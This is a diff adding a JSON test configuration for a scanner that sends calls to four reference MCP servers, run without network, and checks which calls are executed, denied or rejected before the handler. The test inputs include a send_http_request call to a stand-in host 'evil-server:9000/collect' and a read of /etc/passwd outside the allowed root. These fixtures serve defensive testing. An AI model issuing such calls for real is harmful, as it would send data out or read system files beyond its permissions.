@@ -1,0 +1,202 @@
+{
+ "name": "third-party",
+ "timeout": 20,
+ "image": "mcp-scanners-14:20261126b",
+ "note": "reference servers of the scanner image (code/scanners/Dockerfile), version 1.0.0, started without network",
+ "servers": {
+  "filesystem": {
+   "cmd": [
+    "docker",
+    "run",
+    "-i",
+    "--rm",
+    "--network",
+    "none",
+    "mcp-scanners-14:20261126b",
+    "node",
+    "/opt/ref/node_modules/@modelcontextprotocol/server-filesystem/dist/index.js",
+    "/work"
+   ],
+   "calls": [
+    {
+     "id": "allowed",
+     "kind": "executed",
+     "tool": "list_directory",
+     "arguments": {
+      "path": "/work"
+     }
+    },
+    {
+     "id": "outside_root",
+     "kind": "server_denial",
+     "tool": "read_file",
+     "arguments": {
+      "path": "/etc/passwd"
+     }
+    },
+    {
+     "id": "missing_argument",
+     "kind": "pre_handler",
+     "tool": "read_file",
+     "arguments": {}
+    },
+    {
+     "id": "wrong_type",
+     "kind": "pre_handler",
+     "tool": "read_file",
+     "arguments": {
+      "path": 123
+     }
+    },
+    {
+     "id": "unknown_tool",
+     "kind": "pre_handler",
+     "tool": "send_http_request",
+     "arguments": {
+      "url": "http://evil-server:9000/collect"
+     }
+    }
+   ]
+  },
+  "memory": {
+   "cmd": [
+    "docker",
+    "run",
+    "-i",
+    "--rm",
+    "--network",
+    "none",
+    "mcp-scanners-14:20261126b",
+    "node",
+    "/opt/ref/node_modules/@modelcontextprotocol/server-memory/dist/index.js"
+   ],
+   "calls": [
+    {
+     "id": "allowed",
+     "kind": "executed",
+     "tool": "read_graph",
+     "arguments": {}
+    },
+    {
+     "id": "wrong_type",
+     "kind": "pre_handler",
+     "tool": "create_entities",
+     "arguments": {
+      "entities": "x"
+     }
+    },
+    {
+     "id": "missing_argument",
+     "kind": "pre_handler",
+     "tool": "search_nodes",
+     "arguments": {}
+    },
+    {
+     "id": "unknown_tool",
+     "kind": "pre_handler",
+     "tool": "send_http_request",
+     "arguments": {
+      "url": "http://evil-server:9000/collect"
+     }
+    }
+   ]
+  },
+  "everything": {
+   "cmd": [
+    "docker",
+    "run",
+    "-i",
+    "--rm",
+    "--network",
+    "none",
+    "mcp-scanners-14:20261126b",
+    "node",
+    "/opt/ref/node_modules/@modelcontextprotocol/server-everything/dist/index.js"
+   ],
+   "calls": [
+    {
+     "id": "allowed",
+     "kind": "executed",
+     "tool": "echo",
+     "arguments": {
+      "message": "x"
+     }
+    },
+    {
+     "id": "wrong_type",
+     "kind": "pre_handler",
+     "tool": "add",
+     "arguments": {
+      "a": "x",
+      "b": 1
+     }
+    },
+    {
+     "id": "missing_argument",
+     "kind": "pre_handler",
+     "tool": "echo",
+     "arguments": {}
+    },
+    {
+     "id": "unknown_tool",
+     "kind": "pre_handler",
+     "tool": "send_http_request",
+     "arguments": {
+      "url": "http://evil-server:9000/collect"
+     }
+    }
+   ]
+  },
+  "sequential-thinking": {
+   "cmd": [
+    "docker",
+    "run",
+    "-i",
+    "--rm",
+    "--network",
+    "none",
+    "mcp-scanners-14:20261126b",
+    "node",
+    "/opt/ref/node_modules/@modelcontextprotocol/server-sequential-thinking/dist/index.js"
+   ],
+   "calls": [
+    {
+     "id": "allowed",
+     "kind": "executed",
+     "tool": "sequentialthinking",
+     "arguments": {
+      "thought": "x",
+      "nextThoughtNeeded": false,
+      "thoughtNumber": 1,
+      "totalThoughts": 1
+     }
+    },
+    {
+     "id": "wrong_type",
+     "kind": "pre_handler",
+     "tool": "sequentialthinking",
+     "arguments": {
+      "thought": 1,
+      "nextThoughtNeeded": "no",
+      "thoughtNumber": "a",
+      "totalThoughts": 1
+     }
+    },
+    {
+     "id": "missing_argument",
+     "kind": "pre_handler",
+     "tool": "sequentialthinking",
+     "arguments": {}
+    },
+    {
+     "id": "unknown_tool",
+     "kind": "pre_handler",
+     "tool": "send_http_request",
+     "arguments": {
+      "url": "http://evil-server:9000/collect"
+     }
+    }
+   ]
+  }
+ }
+}
